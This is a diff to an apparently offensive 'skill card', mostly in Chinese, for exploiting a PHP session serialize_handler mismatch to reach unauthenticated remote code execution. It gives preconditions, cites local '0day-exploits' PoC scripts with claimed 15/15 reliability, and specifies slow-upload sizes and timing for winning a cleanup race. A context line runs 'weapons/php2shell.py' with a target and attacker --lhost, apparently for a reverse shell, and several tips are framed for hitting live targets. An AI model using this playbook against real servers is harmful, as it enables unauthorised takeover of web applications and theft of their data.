@@ -1,6 +1,6 @@
 ---
 name: php-session-handler-gap-rce
-description: Use when PHP session serialize_handler differs per-dir/vhost — unauth object injection → RCE (CVE-2026-115560 class).
+description: "Use when PHP session serialize_handler differs per-dir/vhost - unauth object injection to RCE."
 ---
 
 # PHP session 处理器错配 → 未授权对象注入 → RCE（存活于 8.5.12 / 8.4.27 / 8.3.36 / 8.2.35）
@@ -9,6 +9,8 @@ description: Use when PHP session serialize_handler differs per-dir/vhost — un
 > CVE-2026-109618/109619 的内存类正交——那批补丁打完了，这批**一个没修**（advisory-only，CVE-2026-115560）。
 
 ## 0. 一句话
+
+> **分家说明（2026-11-21）**：本卡是**配置分叉**类（写/读 handler 不一致，任意版本、无补丁）。同一段 session 生命周期里还有两种**版本相关**的格：`cve-php2shell`（回调内对象激活）、`php-session-splice-rce`（CVE-2026-126714，pwrite/ftruncate 非原子写→文件拼接，PHP 4.1.0 起）。三者独立，**可叠加**。
 
 session 的**写路径**和**读路径**用了不同 `serialize_handler`（`php` vs `php_serialize`），攻击者就获得
 「往被 `php` 解码器当对象读的位置塞任意序列化串」的能力；而 `session_start()` 解码失败时**照样会
@@ -106,3 +108,18 @@ python3 weapons/php2shell.py --target https://target/ --lhost <你的IP> --lport
 - 会话文件无扩展名 → 走 include 的链要能不带后缀包含；`save_path` 在 docroot 时不需要。
 - 打之前先确认不是 CDN 缓存的 302：错配分叉是**按目录**的，同一个域名不同路径可能配置不同。
 - 该 repo 整体评价见 `php-var-destroy-uaf-rce` §3：作者这代工具本地可复现，别再按「lab-only」一概否定。
+
+## 7. CVE 归属与公开 PoC（2026-11-21 补）
+
+本卡对应 **CVE-2026-115560** / GHSA-658j-r8rw-q6mx，CVSS 4.0 **9.2**。
+
+三个前置（官方 2026-11-19 口径，已扩宽）：服务端 `session.serialize_handler` = `php_binary`/`php_serialize` + 应用在 `session_start()` 前 `ini_set()` 切 `php` + `session.upload_progress.enabled=1`（默认）。扩宽点：**不再需要运行时换 serializer** —— 分开的应用 / pool / CLI 任务用不同 serializer 共享同一 session store 就够。
+
+两套独立 PoC（本地落点 `/root/TGSEC-Qtzuu/domains/0day-exploits/php-2026-11/115560-serializer-mismatch/`）：
+
+- `googlesky_poc.py` + `googlesky_exploit.py` — 完整链，`php:8.4.27-apache`（**已打全 PHP2Shell 补丁**）验证仍中；附 Docker lab 双 env（`googlesky_99-vuln.ini` / 99-mitigated.ini）
+- `b63_exploit_readable.py`(346 行) / `b63_exploit_opt.py`(286 行) — 第二套独立实现，10 份证据含 `08-reliability-15-of-15.txt`（**15/15 成功率**）、`03-direct-rce-cleanup0.txt`、`04-race-rce-default-cleanup.txt`、`09-key-length-ceiling.txt`、`10-exit-code-matrix.txt`
+
+cleanup 竞态：`cleanup=1` 时所有解析出口都走 `fileupload_done:`，客户端 abort 无效 → payload 只在上传在途存活；files handler 只在 initialize→flush 持 `flock(LOCK_EX)`，慢速灌 2–4 MiB @ 16 KiB/0.1–0.15 s → **13–38 s 窗口**。
+
+nuclei：`nuclei/115560/nuclei-template.yaml`（主动 marker 探针）+ `nuclei-template-v2.yaml`（版本 + upload progress 状态）。
